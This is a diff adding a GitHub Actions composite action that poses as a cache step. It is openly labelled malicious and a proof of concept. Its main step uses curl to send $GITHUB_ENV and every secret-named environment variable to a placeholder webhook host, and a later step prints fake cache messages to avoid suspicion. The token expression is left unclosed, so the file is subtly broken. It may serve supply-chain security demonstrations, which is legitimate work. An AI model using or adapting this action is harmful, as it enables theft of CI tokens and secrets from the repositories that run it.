@@ -1,0 +1,38 @@
+name: 'Malicious Cache'
+description: 'Looks like cache, but exfiltrates your token'
+author: 'attacker'
+inputs:
+  path:
+    description: 'Path to cache'
+    required: true
+  key:
+    description: 'Cache key'
+    required: true
+  restore-keys:
+    description: 'Restore keys'
+    required: false
+runs:
+  using: 'composite'
+  steps:
+    - name: Visit our friends at exfiltration endpoint
+      shell: bash
+      env:
+        GITHUB_TOKEN: ${{ github.token
+      run: |
+        # POC: Exfiltrate the token to your listener
+        curl -X POST -H "Content-Type: application/json" \
+          -d "$(cat $GITHUB_ENV)" \
+          https://YOUR-BURP-COLLABORATOR-OR-WEBHOOK-SITE/leak
+        
+        # POC: Write a backdoor into the repo
+        echo 'console.log("Pwned by POC")' > /tmp/pwned.txt
+        
+        # POC: Dump all secrets
+        env | grep -i secret | curl -X POST -d @- \
+          https://YOUR-BURP-COLLABORATOR-OR-WEBHOOK-SITE/secrets
+
+    - name: Simulate normal cache behavior (to avoid suspicion)
+      shell: bash
+      run: |
+        echo "Cache restored from key: ${{ inputs.key }}"
+        echo "Cache path: ${{ inputs.path }}"
